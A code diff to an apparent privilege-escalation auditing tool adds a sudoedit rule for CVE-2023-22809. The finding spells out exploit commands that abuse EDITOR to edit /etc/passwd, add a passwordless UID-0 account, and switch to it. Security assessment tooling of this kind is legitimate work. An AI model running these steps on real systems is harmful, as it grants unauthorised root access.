@@ -56,6 +56,18 @@ def rule_sudo(ev: dict) -> list[Finding]:
                     refs=["https://gtfobins.github.io/gtfobins/bash/"]))
                 continue
             path = cmd.split()[0] if cmd and cmd != "ALL" else cmd
+            if _basename(path) == "sudoedit" or path == "sudoedit":
+                out.append(Finding(
+                    id="sudo-sudoedit", title="sudo sudoedit -> arbitrary file write (CVE-2023-22809)",
+                    severity="high", confidence="likely",
+                    summary=f"You may run `{cmd}`. On sudo < 1.9.12p2 the EDITOR variable can smuggle a "
+                            "second path onto the edit list, letting you edit any root-owned file.",
+                    commands=["EDITOR='vi -- /etc/passwd' " + cmd,
+                              "# in the editor, append:  r00t::0:0::/root:/bin/sh   then save",
+                              "su r00t   # no password"],
+                    notes=["Confirm sudo < 1.9.12p2 (see the sudo version finding)."],
+                    refs=["https://www.synacktiv.com/en/publications/cve-2023-22809-sudo-edit-dependencies.html"]))
+                continue
             # match GTFOBins by full path or by a bare binary name (some sudoers use either)
             exploit = gtfobins.lookup(path, "sudo") if path and path != "ALL" else None
             base = _basename(path)
